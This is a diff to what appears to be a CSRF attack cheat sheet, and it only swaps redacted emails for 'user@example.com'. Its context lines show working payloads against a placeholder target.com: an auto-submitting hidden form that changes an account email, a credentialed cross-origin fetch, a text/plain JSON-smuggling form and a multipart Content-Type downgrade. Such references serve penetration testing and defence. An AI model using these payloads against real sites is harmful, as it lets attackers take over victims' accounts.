@@ -125,8 +125,8 @@ Chrome has a 2-minute exception where Lax cookies ARE sent on cross-site POSTs i
 <html>
 <body>
 <form id="csrf" action="https://target.com/account/email/change" method="POST">
-  <input type="hidden" name="email" value="<EMAIL-REDACTED>">
-  <input type="hidden" name="confirm_email" value="<EMAIL-REDACTED>">
+  <input type="hidden" name="email" value="user@example.com">
+  <input type="hidden" name="confirm_email" value="user@example.com">
 </form>
 <script>document.getElementById('csrf').submit();</script>
 </body>
@@ -171,7 +171,7 @@ fetch('https://target.com/api/v1/change-email', {
   method: 'POST',
   credentials: 'include',
   headers: {'Content-Type': 'application/json'},
-  body: JSON.stringify({email: '<EMAIL-REDACTED>'})
+  body: JSON.stringify({email: 'user@example.com'})
 });
 ```
 **Requires**: `Access-Control-Allow-Origin: https://attacker.com` AND `Access-Control-Allow-Credentials: true`
@@ -182,10 +182,10 @@ Can't do proper JSON CSRF from HTML form (forms can only send `application/x-www
 **Trick — Content-Type Downgrade**: If server processes `text/plain` body as JSON:
 ```html
 <form enctype="text/plain" method="POST" action="https://target.com/api">
-  <input name='{"email":"<EMAIL-REDACTED>","ignore":"' value='"}'>
+  <input name='{"email":"user@example.com","ignore":"' value='"}'>
 </form>
 ```
-Resulting body: `{"email":"<EMAIL-REDACTED>","ignore":"="}`
+Resulting body: `{"email":"user@example.com","ignore":"="}`
 
 ---
 
@@ -194,7 +194,7 @@ Resulting body: `{"email":"<EMAIL-REDACTED>","ignore":"="}`
 When changing `Content-Type` from `application/json` to `multipart/form-data` and request still works:
 ```html
 <form method="POST" action="https://target.com/api/update" enctype="multipart/form-data">
-  <input name="email" value="<EMAIL-REDACTED>">
+  <input name="email" value="user@example.com">
 </form>
 ```
 
